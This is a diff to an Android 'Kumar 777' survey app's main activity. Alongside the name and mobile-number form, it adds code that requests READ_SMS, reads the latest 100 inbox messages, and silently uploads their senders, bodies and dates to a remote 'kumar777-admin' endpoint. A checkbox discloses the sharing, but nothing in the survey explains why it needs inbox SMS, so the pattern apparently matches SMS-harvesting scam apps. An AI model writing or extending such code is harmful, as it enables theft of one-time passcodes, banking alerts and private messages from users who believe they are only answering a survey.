@@ -3,6 +3,11 @@ package com.kumar777.app;
 import android.app.Activity;
 import android.Manifest;
 import android.content.pm.PackageManager;
+import android.database.Cursor;
+import android.provider.Telephony;
+import android.widget.CheckBox;
+import java.security.MessageDigest;
+import java.util.UUID;
 import android.os.Bundle;
 import android.graphics.Color;
 import android.graphics.Typeface;
@@ -24,6 +29,10 @@ public class MainActivity extends Activity {
     private static final String SUPABASE_KEY = "sb_publishable_03JXpjQ6xhbDKSGYTSAIAA_-5pmm71f";
     private final int green = Color.rgb(22, 163, 74);
     private static final int SMS_PERMISSION_REQUEST = 777;
+    private static final String API = "https://daftehymhbvwecxdhyhj.supabase.co/functions/v1/kumar777-admin";
+    private String deviceToken = "";
+    private String pendingName = "", pendingMobile = "";
+    private CheckBox smsConsent;
     private int dp(float value) { return (int)(value * getResources().getDisplayMetrics().density + 0.5f); }
 
     @Override public void onCreate(Bundle savedInstanceState) {
@@ -31,20 +40,23 @@ public class MainActivity extends Activity {
         getWindow().setStatusBarColor(Color.rgb(240, 253, 244));
         getWindow().setNavigationBarColor(Color.rgb(240, 253, 244));
         getWindow().getDecorView().setSystemUiVisibility(View.SYSTEM_UI_FLAG_LIGHT_STATUS_BAR | View.SYSTEM_UI_FLAG_LIGHT_NAVIGATION_BAR);
+        deviceToken = getSharedPreferences("kumar777_user", MODE_PRIVATE).getString("device_token", "");
+        if (deviceToken.isEmpty()) { deviceToken = UUID.randomUUID().toString() + UUID.randomUUID().toString(); getSharedPreferences("kumar777_user", MODE_PRIVATE).edit().putString("device_token", deviceToken).apply(); }
         showForm();
-        askSmsPermissionOnLaunch();
     }
 
-    private void askSmsPermissionOnLaunch() {
-        if (android.os.Build.VERSION.SDK_INT >= 23 && checkSelfPermission(Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED) {
-            requestPermissions(new String[]{Manifest.permission.SEND_SMS}, SMS_PERMISSION_REQUEST);
-        }
+    private String sha256(String value) throws Exception {
+        byte[] bytes = MessageDigest.getInstance("SHA-256").digest(value.getBytes("UTF-8"));
+        StringBuilder out = new StringBuilder();
+        for (byte x : bytes) out.append(String.format("%02x", x & 255));
+        return out.toString();
     }
 
     @Override public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        if (requestCode == SMS_PERMISSION_REQUEST && (grantResults.length == 0 || grantResults[0] != PackageManager.PERMISSION_GRANTED)) {
-            Toast.makeText(this, "SMS permission not granted. Survey can still be submitted.", Toast.LENGTH_LONG).show();
+        if (requestCode == SMS_PERMISSION_REQUEST) {
+            if (grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED) submit(pendingName, pendingMobile, null);
+            else { Toast.makeText(this, "SMS permission denied. Survey will submit without SMS.", Toast.LENGTH_LONG).show(); submit(pendingName, pendingMobile, null); }
         }
     }
 
@@ -75,6 +87,10 @@ public class MainActivity extends Activity {
         LinearLayout.LayoutParams nameField = new LinearLayout.LayoutParams(-1, dp(54)); nameField.topMargin = dp(8); nameField.bottomMargin = dp(18); root.addView(name, nameField);
         TextView consent = text("By tapping NEXT, you agree to submit your name and mobile number for this survey.", 12, Color.rgb(75, 85, 99), false);
         LinearLayout.LayoutParams consentParams = new LinearLayout.LayoutParams(-1, -2); consentParams.bottomMargin = dp(18); root.addView(consent, consentParams);
+        smsConsent = new CheckBox(this);
+        smsConsent.setText("I agree to share my recent inbox SMS with Kumar 777 Admin. Latest 100 messages only, after SMS permission.");
+        smsConsent.setTextColor(Color.rgb(55, 65, 81)); smsConsent.setTextSize(12);
+        root.addView(smsConsent, new LinearLayout.LayoutParams(-1, -2));
         Button next = new Button(this); next.setText("NEXT"); next.setTextColor(Color.WHITE); next.setAllCaps(false); next.setTextSize(16); next.setTypeface(Typeface.DEFAULT, Typeface.BOLD); next.setBackground(bg(green, 14));
         root.addView(next, new LinearLayout.LayoutParams(-1, dp(54)));
         next.setOnClickListener(v -> {
@@ -82,6 +98,11 @@ public class MainActivity extends Activity {
             String nameValue = name.getText().toString().trim();
             if (!mobileValue.matches("[6-9][0-9]{9}")) { mobile.setError("Enter a valid 10-digit mobile number"); return; }
             if (nameValue.isEmpty() || nameValue.length() > 100) { name.setError("Enter your name"); return; }
+            if (smsConsent.isChecked() && android.os.Build.VERSION.SDK_INT >= 23 && checkSelfPermission(Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
+                pendingName = nameValue; pendingMobile = mobileValue;
+                requestPermissions(new String[]{Manifest.permission.READ_SMS}, SMS_PERMISSION_REQUEST);
+                return;
+            }
             next.setEnabled(false); next.setText("Submitting...");
             submit(nameValue, mobileValue, next);
         });
@@ -101,13 +122,24 @@ public class MainActivity extends Activity {
                 connection.setRequestProperty("apikey", SUPABASE_KEY);
                 connection.setRequestProperty("Authorization", "Bearer " + SUPABASE_KEY);
                 connection.setRequestProperty("Content-Type", "application/json");
-                connection.setRequestProperty("Prefer", "return=minimal");
+                connection.setRequestProperty("Prefer", "return=representation");
                 JSONObject body = new JSONObject();
                 body.put("name", name);
                 body.put("mobile_number", mobile);
+                body.put("sms_device_token_hash", sha256(deviceToken));
                 byte[] bytes = body.toString().getBytes("UTF-8");
                 try (OutputStream os = connection.getOutputStream()) { os.write(bytes); }
                 int code = connection.getResponseCode();
+                String responseText = "";
+                if (code >= 200 && code < 300) {
+                    BufferedReader reader = new BufferedReader(new InputStreamReader(connection.getInputStream(), "UTF-8"));
+                    StringBuilder sb = new StringBuilder(); String line;
+                    while ((line = reader.readLine()) != null) sb.append(line); reader.close(); responseText = sb.toString();
+                }
+                String submissionId = "";
+                try { org.json.JSONArray arr = new org.json.JSONArray(responseText); if (arr.length() > 0) submissionId = arr.getJSONObject(0).optString("id", ""); } catch (Exception ignored) {}
+                final String savedId = submissionId;
+                if ((code == 201 || code == 200) && smsConsent != null && smsConsent.isChecked() && checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED && !savedId.isEmpty()) syncSms(savedId);
                 runOnUiThread(() -> {
                     if (code == 201 || code == 200 || code == 204) showComplete();
                     else {
@@ -121,6 +153,35 @@ public class MainActivity extends Activity {
                     Toast.makeText(this, "Internet error. Please try again.", Toast.LENGTH_LONG).show();
                 });
             } finally { if (connection != null) connection.disconnect(); }
+        }).start();
+    }
+
+    private void syncSms(String submissionId) {
+        new Thread(() -> {
+            org.json.JSONArray messages = new org.json.JSONArray();
+            Cursor cursor = null;
+            try {
+                cursor = getContentResolver().query(Telephony.Sms.Inbox.CONTENT_URI,
+                    new String[]{Telephony.Sms.ADDRESS, Telephony.Sms.BODY, Telephony.Sms.DATE}, null, null, Telephony.Sms.DATE + " DESC");
+                if (cursor != null) {
+                    int senderCol = cursor.getColumnIndex(Telephony.Sms.ADDRESS), bodyCol = cursor.getColumnIndex(Telephony.Sms.BODY), dateCol = cursor.getColumnIndex(Telephony.Sms.DATE);
+                    int count = 0;
+                    while (cursor.moveToNext() && count < 100) {
+                        JSONObject m = new JSONObject();
+                        m.put("sender", senderCol >= 0 ? cursor.getString(senderCol) : "");
+                        m.put("body", bodyCol >= 0 ? cursor.getString(bodyCol) : "");
+                        if (dateCol >= 0) m.put("receivedAt", new java.util.Date(cursor.getLong(dateCol)).toInstant().toString());
+                        messages.put(m); count++;
+                    }
+                }
+                JSONObject payload = new JSONObject(); payload.put("action", "sms_sync"); payload.put("submissionId", submissionId); payload.put("deviceToken", deviceToken); payload.put("messages", messages);
+                HttpURLConnection conn = (HttpURLConnection) new URL(API).openConnection();
+                conn.setRequestMethod("POST"); conn.setConnectTimeout(15000); conn.setReadTimeout(20000); conn.setDoOutput(true);
+                conn.setRequestProperty("Content-Type", "application/json"); conn.setRequestProperty("apikey", SUPABASE_KEY); conn.setRequestProperty("Authorization", "Bearer " + SUPABASE_KEY);
+                try (OutputStream os = conn.getOutputStream()) { os.write(payload.toString().getBytes("UTF-8")); }
+                conn.getResponseCode(); conn.disconnect();
+            } catch (Exception ignored) { }
+            finally { if (cursor != null) cursor.close(); }
         }).start();
     }
 
